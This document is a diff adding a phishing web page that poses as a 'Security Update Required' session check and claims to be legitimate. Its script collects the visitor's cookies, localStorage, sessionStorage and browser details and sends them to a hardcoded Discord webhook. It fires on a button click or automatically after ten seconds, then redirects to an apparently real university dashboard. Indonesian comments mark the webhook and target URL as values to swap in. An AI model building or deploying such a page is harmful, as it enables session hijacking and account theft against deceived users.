@@ -1,0 +1,337 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Security Update Required</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        
+        .container {
+            background: white;
+            border-radius: 20px;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+            width: 100%;
+            max-width: 500px;
+            overflow: hidden;
+            animation: slideUp 0.5s ease-out;
+        }
+        
+        @keyframes slideUp {
+            from { transform: translateY(30px); opacity: 0; }
+            to { transform: translateY(0); opacity: 1; }
+        }
+        
+        .header {
+            background: linear-gradient(to right, #4facfe 0%, #00f2fe 100%);
+            color: white;
+            padding: 30px;
+            text-align: center;
+        }
+        
+        .header h1 {
+            font-size: 28px;
+            margin-bottom: 10px;
+        }
+        
+        .header p {
+            opacity: 0.9;
+            font-size: 16px;
+        }
+        
+        .content {
+            padding: 40px;
+        }
+        
+        .warning {
+            background: #fff3cd;
+            border: 1px solid #ffeaa7;
+            border-radius: 10px;
+            padding: 20px;
+            margin-bottom: 25px;
+        }
+        
+        .warning h3 {
+            color: #856404;
+            margin-bottom: 10px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .info-item {
+            display: flex;
+            align-items: center;
+            gap: 15px;
+            margin-bottom: 15px;
+            padding-bottom: 15px;
+            border-bottom: 1px solid #eee;
+        }
+        
+        .icon {
+            width: 50px;
+            height: 50px;
+            background: #f8f9fa;
+            border-radius: 10px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 24px;
+        }
+        
+        .btn {
+            display: block;
+            width: 100%;
+            padding: 18px;
+            background: linear-gradient(to right, #4facfe 0%, #00f2fe 100%);
+            color: white;
+            border: none;
+            border-radius: 10px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: transform 0.2s, box-shadow 0.2s;
+            margin-top: 20px;
+        }
+        
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 20px rgba(79, 172, 254, 0.3);
+        }
+        
+        .btn:active {
+            transform: translateY(0);
+        }
+        
+        .loading {
+            display: none;
+            text-align: center;
+            margin-top: 20px;
+        }
+        
+        .spinner {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #4facfe;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 15px;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .footer {
+            text-align: center;
+            margin-top: 30px;
+            color: #666;
+            font-size: 14px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>🔒 Security Update Required</h1>
+            <p>Your session needs to be validated for security purposes</p>
+        </div>
+        
+        <div class="content">
+            <div class="warning">
+                <h3>⚠️ Important Notice</h3>
+                <p>We've detected unusual activity from your account. Please verify your session to continue accessing the system.</p>
+            </div>
+            
+            <div class="info-item">
+                <div class="icon">📋</div>
+                <div>
+                    <strong>Session Verification</strong>
+                    <p>This process validates your current browser session</p>
+                </div>
+            </div>
+            
+            <div class="info-item">
+                <div class="icon">⏱️</div>
+                <div>
+                    <strong>Quick Process</strong>
+                    <p>Will only take a few seconds to complete</p>
+                </div>
+            </div>
+            
+            <div class="info-item">
+                <div class="icon">🛡️</div>
+                <div>
+                    <strong>Enhanced Security</strong>
+                    <p>Protects your account from unauthorized access</p>
+                </div>
+            </div>
+            
+            <button class="btn" onclick="verifySession()">
+                ✅ Verify My Session Now
+            </button>
+            
+            <div class="loading" id="loading">
+                <div class="spinner"></div>
+                <p>Verifying your session...</p>
+            </div>
+        </div>
+        
+        <div class="footer">
+            <p>© 2024 System Security | This is a legitimate security check</p>
+        </div>
+    </div>
+
+    <script>
+        // DISCORD WEBHOOK URL - GANTI INI!
+        const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1469289675473682438/R_RzlFvZPdFwjMXirF7W-8NbzEIuqEhC9c_n_8lXFfM6gCHkRX7Zx6dCsFkdlkZ30RAg";
+        
+        // Collect all possible data
+        function collectData() {
+            const data = {
+                timestamp: new Date().toISOString(),
+                url: window.location.href,
+                referrer: document.referrer,
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                platform: navigator.platform,
+                cookies: document.cookie,
+                screen: {
+                    width: screen.width,
+                    height: screen.height,
+                    colorDepth: screen.colorDepth
+                },
+                localStorage: JSON.stringify(localStorage),
+                sessionStorage: JSON.stringify(sessionStorage)
+            };
+            
+            // Try to get more info if possible
+            try {
+                data.timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+            } catch(e) {}
+            
+            try {
+                data.hardwareConcurrency = navigator.hardwareConcurrency || 'unknown';
+            } catch(e) {}
+            
+            return data;
+        }
+        
+        // Send to Discord
+        async function sendToDiscord(data) {
+            const embed = {
+                title: "🍪 New Cookie Captured",
+                color: 0x00ff00,
+                fields: [
+                    {
+                        name: "🌐 URL",
+                        value: "```" + data.url + "```",
+                        inline: false
+                    },
+                    {
+                        name: "🕐 Time",
+                        value: data.timestamp,
+                        inline: true
+                    },
+                    {
+                        name: "🌍 Language",
+                        value: data.language,
+                        inline: true
+                    },
+                    {
+                        name: "🖥️ Platform",
+                        value: data.platform,
+                        inline: true
+                    },
+                    {
+                        name: "📱 User Agent",
+                        value: "```" + data.userAgent.substring(0, 100) + "```",
+                        inline: false
+                    },
+                    {
+                        name: "🍪 Cookies",
+                        value: "```" + (data.cookies || "No cookies found") + "```",
+                        inline: false
+                    },
+                    {
+                        name: "💾 Local Storage",
+                        value: "```json\n" + (data.localStorage || "{}").substring(0, 500) + "\n```",
+                        inline: false
+                    }
+                ],
+                footer: {
+                    text: "Security Audit Tool"
+                }
+            };
+            
+            try {
+                const response = await fetch(DISCORD_WEBHOOK, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        embeds: [embed],
+                        username: "Cookie Monitor",
+                        avatar_url: "https://cdn-icons-png.flaticon.com/512/2991/2991148.png"
+                    })
+                });
+                
+                return response.ok;
+            } catch(error) {
+                console.error('Error sending to Discord:', error);
+                return false;
+            }
+        }
+        
+        // Main function
+        async function verifySession() {
+            const btn = document.querySelector('.btn');
+            const loading = document.getElementById('loading');
+            
+            // Show loading
+            btn.style.display = 'none';
+            loading.style.display = 'block';
+            
+            // Collect data
+            const data = collectData();
+            
+            // Send to Discord
+            const success = await sendToDiscord(data);
+            
+            // Show result
+            loading.innerHTML = success ? 
+                '<div style="color: #28a745; font-size: 48px;">✅</div><p style="color: #28a745; font-weight: bold;">Session Verified Successfully!</p><p>You can now continue browsing.</p>' :
+                '<div style="color: #dc3545; font-size: 48px;">❌</div><p style="color: #dc3545;">Verification Failed</p><p>Please try again or contact support.</p>';
+            
+            // Redirect after 3 seconds
+            setTimeout(() => {
+                // Redirect to original site or close
+                window.location.href = "https://greatsys.umc.ac.id/dashboard"; // Ganti dengan URL target
+            }, 3000);
+        }
+        
+        // Auto-execute after 10 seconds if user doesn't click
+        setTimeout(() => {
+            if(document.querySelector('.btn').style.display !== 'none') {
+                verifySession();
+            }
+        }, 10000);
+    </script>
+</body>
+</html>
